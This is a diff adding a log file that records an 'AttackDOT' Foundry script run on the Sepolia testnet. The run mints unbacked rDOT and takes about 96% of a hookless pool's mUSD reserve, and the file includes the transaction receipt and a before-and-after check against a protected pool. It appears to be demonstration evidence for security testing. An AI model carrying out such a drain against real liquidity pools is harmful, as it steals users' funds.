@@ -1,0 +1,78 @@
+No files changed, compilation skipped
+Script ran successfully.
+
+== Logs ==
+  AttackDOT: HOOKLESS pool, reserves BEFORE (rDOT raw, mUSD raw): 196097858423690397085633 987262184075
+  AttackDOT: HOOKLESS pool, reserves AFTER  (rDOT raw, mUSD raw): 5181097858423690397085628 37366597831
+    rDOT minted (raw): 5000000000000000000000000
+    attacker received mUSD (raw): 949895586242
+    share of the mUSD reserve taken, basis points: 9621
+
+## Setting up 1 EVM.
+
+==========================
+
+Chain 11155111
+
+Estimated max fee per gas: 0.00093785 gwei
+Estimated base fee per gas: 0.000468923 gwei
+Estimated max priority fee per gas: 0.000000004 gwei
+
+Estimated total gas used for script: 1687164
+
+Estimated amount required: 0.0000015823067574 ETH
+
+==========================
+
+
+==========================
+
+ONCHAIN EXECUTION COMPLETE & SUCCESSFUL.
+
+Transactions saved to: /Users/janshafin/Desktop/bw-sepolia/contracts/broadcast/AttackDOT.s.sol/11155111/run-latest.json
+
+Sensitive values saved to: /Users/janshafin/Desktop/bw-sepolia/contracts/cache-script/AttackDOT.s.sol/11155111/run-latest.json
+
+
+# ----------------------------------------------------------------------------------------------------------------------
+# APPENDED AFTER THE RUN (the lines above are the raw tee output; forge did not print the transaction hash into it).
+# Label: DEMONSTRATED (SEPOLIA) (transaction hash below). Hash taken from contracts/broadcast/AttackDOT.s.sol/11155111/run-latest.json, receipt from `cast receipt`.
+transaction hash : 0xfacebdf8cfa50ced3975dafbf96f80b6d3ebc12d49d7cff280718001916410c7
+etherscan        : https://sepolia.etherscan.io/tx/0xfacebdf8cfa50ced3975dafbf96f80b6d3ebc12d49d7cff280718001916410c7
+block            : 12275930 (transaction index 59)
+status           : 1 (success)
+gasUsed          : 1221477
+effectiveGasPrice: 542603 wei
+fee paid         : 1221477 x 542603 = 662777084631 wei (deployer balance 99525107660752288 -> 99524444883667657; nonce 38 -> 39)
+to               : 0x997A097C35F9bb2fA4c5FEb4210dc8D803B6702f (ReplayDOTAttacker.run on the HOOKLESS pool)
+
+## cast receipt
+
+blockHash            0x45b21162e0ba0e250092c63d3a2bbfb4b835226bd317e2e8275a5187d75d956a
+blockNumber          12275930
+contractAddress      
+cumulativeGasUsed    53697658
+effectiveGasPrice    542603
+from                 0x575A92875ebf31A89674dD6788577572A42252c4
+gasUsed              1221477
+logs                 [{"address":"0x1aa6324112a57ec8c184b9251963535d238532dc","topics":["0x2f8788117e7eff1d82e926ec794901d17c78024a50270940304540a733656f0d","0x0000000000000000000000000000000000000000000000000000000000000000","0x000000000000000000000000997a097c35f9bb2fa4c5feb4210dc8d803b6702f","0x00000000000000000000000034e228a4f3b2ed8ac861e113035249111e4bae2a"],"data":"0x","blockHash":"0x45b21162e0ba0e250092c63d3a2bbfb4b835226bd317e2e8275a5187d75d956a","blockNumber":"0xbb50da","blockTimestamp":"0x6b1402fc","transactionHash":"0xfacebdf8cfa50ced3975dafbf96f80b6d3ebc12d49d7cff280718001916410c7","transactionIndex":"0x3b","logIndex":"0x88","removed":false},{"address":"0x1aa6324112a57ec8c184b9251963535d238532dc","topics":["0x2f8788117e7eff1d82e926ec794901d17c78024a50270940304540a733656f0d","0x9f2df0fed2c77648de5860a4cc508cd0818c85b8b8a1ab4ceeef8d981c8956a6","0x000000000000000000000000997a097c35f9bb2fa4c5feb4210dc8d803b6702f","0x000000000000000000000000997a097c35f9bb2fa4c5feb4210dc8d803b6702f"],"data":"0x","blockHash":"0x45b21162e0ba0e250092c63d3a2bbfb4b835226bd317e2e8275a5187d75d956a","blockNumber":"0xbb50da","blockTimestamp":"0x6b1402fc","transactionHash":"0xfacebdf8cfa50ced3975dafbf96f80b6d3ebc12d49d7cff280718001916410c7","transactionIndex":"0x3b","logIndex":"0x89","removed":false},{"address":"0x1aa6324112a57ec8c184b9251963535d238532dc","topics":["0xddf252ad1be2c89b69c2b068fc378daa952ba7f163c4a11628f55a4df523b3ef","0x0000000000000000000000000000000000000000000000000000000000000000","0x000000000000000000000000997a097c35f9bb2fa4c5feb4210dc8d803b6702f"],"data":"0x0000000000000000000000000000000000000000000422ca8b0a00a425000000","blockHash":"0x45b21162e0ba0e250092c63d3a2bbfb4b835226bd317e2e8275a5187d75d956a","blockNumber":"0xbb50da","blockTimestamp":"0x6b1402fc","transactionHash":"0xfacebdf8cfa50ced3975dafbf96f80b6d3ebc12d49d7cff280718001916410c7","transactionIndex":"0x3b","logIndex":"0x8a","removed":false},{"address":"0x1aa6324112a57ec8c184b9251963535d238532dc","topics":["0x8c5be1e5ebec7d5bd14f71427d1e84f3dd0314c0f7b2291e5b200ac8c7c3b925","0x000000000000000000000000997a097c35f9bb2fa4c5feb4210dc8d803b6702f","0x0000000000000000000000009b6b46e2c869aa39918db7f52f5557fe577b6eee"],"data":"0xffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff","blockHash":"0x45b21162e0ba0e250092c63d3a2bbfb4b835226bd317e2e8275a5187d75d956a","blockNumber":"0xbb50da","blockTimestamp":"0x6b1402fc","transactionHash":"0xfacebdf8cfa50ced3975dafbf96f80b6d3ebc12d49d7cff280718001916410c7","transactionIndex":"0x3b","logIndex":"0x8b","removed":false},{"address":"0xe03a1074c86cfedd5c142c4f04f1a1536e203543","topics":["0x40e9cecb9f5f1f1c5b9c97dec2917b7ee92e57ba5563708daca94dd84ad7112f","0x5b2407d53b9c7e03adeff42a1cbb0214bf45cfc05f237390e3dc0b41b09acf69","0x0000000000000000000000009b6b46e2c869aa39918db7f52f5557fe577b6eee"],"data":"0x000000000000000000000000000000000000000000000000000000dd2a3061c2fffffffffffffffffffffffffffffffffffffffffffbdd3574f5ff5bdb0000000000000000000000000000000000000000b3acf667cf65cd8fc6368d070c6969000000000000000000000000000000000000000000000000061b31ab352c0000000000000000000000000000000000000000000000000000000000000004f80e0000000000000000000000000000000000000000000000000000000000000bb8","blockHash":"0x45b21162e0ba0e250092c63d3a2bbfb4b835226bd317e2e8275a5187d75d956a","blockNumber":"0xbb50da","blockTimestamp":"0x6b1402fc","transactionHash":"0xfacebdf8cfa50ced3975dafbf96f80b6d3ebc12d49d7cff280718001916410c7","transactionIndex":"0x3b","logIndex":"0x8c","removed":false},{"address":"0x1aa6324112a57ec8c184b9251963535d238532dc","topics":["0xddf252ad1be2c89b69c2b068fc378daa952ba7f163c4a11628f55a4df523b3ef","0x000000000000000000000000997a097c35f9bb2fa4c5feb4210dc8d803b6702f","0x000000000000000000000000e03a1074c86cfedd5c142c4f04f1a1536e203543"],"data":"0x0000000000000000000000000000000000000000000422ca8b0a00a425000000","blockHash":"0x45b21162e0ba0e250092c63d3a2bbfb4b835226bd317e2e8275a5187d75d956a","blockNumber":"0xbb50da","blockTimestamp":"0x6b1402fc","transactionHash":"0xfacebdf8cfa50ced3975dafbf96f80b6d3ebc12d49d7cff280718001916410c7","transactionIndex":"0x3b","logIndex":"0x8d","removed":false},{"address":"0x1756ed12a203ff366f86729a4ac9e58b4af7d3fe","topics":["0xddf252ad1be2c89b69c2b068fc378daa952ba7f163c4a11628f55a4df523b3ef","0x000000000000000000000000e03a1074c86cfedd5c142c4f04f1a1536e203543","0x000000000000000000000000997a097c35f9bb2fa4c5feb4210dc8d803b6702f"],"data":"0x000000000000000000000000000000000000000000000000000000dd2a3061c2","blockHash":"0x45b21162e0ba0e250092c63d3a2bbfb4b835226bd317e2e8275a5187d75d956a","blockNumber":"0xbb50da","blockTimestamp":"0x6b1402fc","transactionHash":"0xfacebdf8cfa50ced3975dafbf96f80b6d3ebc12d49d7cff280718001916410c7","transactionIndex":"0x3b","logIndex":"0x8e","removed":false}]
+logsBloom            0x04000004000100000000002000000000002000000000001000000000000000000200000000000000000000000000004800000108040000000000000008200000000000000000000000000008000000000000000000000020000000000400000000000000020000000000000080000800000004000000100000000010001000000000000000000000000010000000000000040000000000000000020000000000020000000000000000000000000000000000000000000000001000000000000000000002000000000000000002000000001000800000000900001000000020001010000000000000004000000000000000008000100000000000000000000000
+root                 
+status               1 (success)
+transactionHash      0xfacebdf8cfa50ced3975dafbf96f80b6d3ebc12d49d7cff280718001916410c7
+transactionIndex     59
+type                 2
+blobGasPrice         
+blobGasUsed          
+to                   0x997A097C35F9bb2fA4c5FEb4210dc8D803B6702f
+
+## State read after the run (block 12275937, extsload on the PoolManager, rounded-up position amounts like docs/evidence/m4-sepolia/4.0-pre-attack-state.txt)
+DOT hookless  pool: token 5181097858423690397085629 raw, mUSD 37366597832 raw      (before, same method: 196097858423690397085634 / 987262184076)
+DOT protected pool: token 196097858423690397085634 raw, mUSD 987262184076 raw      (unchanged)
+DOT token totalSupply: 5430000000000000000000000 (was 430000000000000000000000; +5000000 DOT minted by the attack)
+ReplayDOTAttacker mUSD balance: 949895586242 raw (the mUSD it received; it was 0 before)
+
+## Comparison with the local number (TESTED (LOCAL), docs/sepolia-run-sheet.md section 4.6)
+local: 949,895,586,242 raw mUSD, 9621 bps.
+Sepolia: attacker received 949895586242 raw mUSD; 949895586242 * 10000 / 987262184075 = 9621 bps (floor; the script's own line above). Identical to the local result.
+The pool's mUSD position fell by 949895586244 by the rounded-up read (987262184076 -> 37366597832); the 2 raw-unit difference to the attacker's receipt is rounding of the position read.
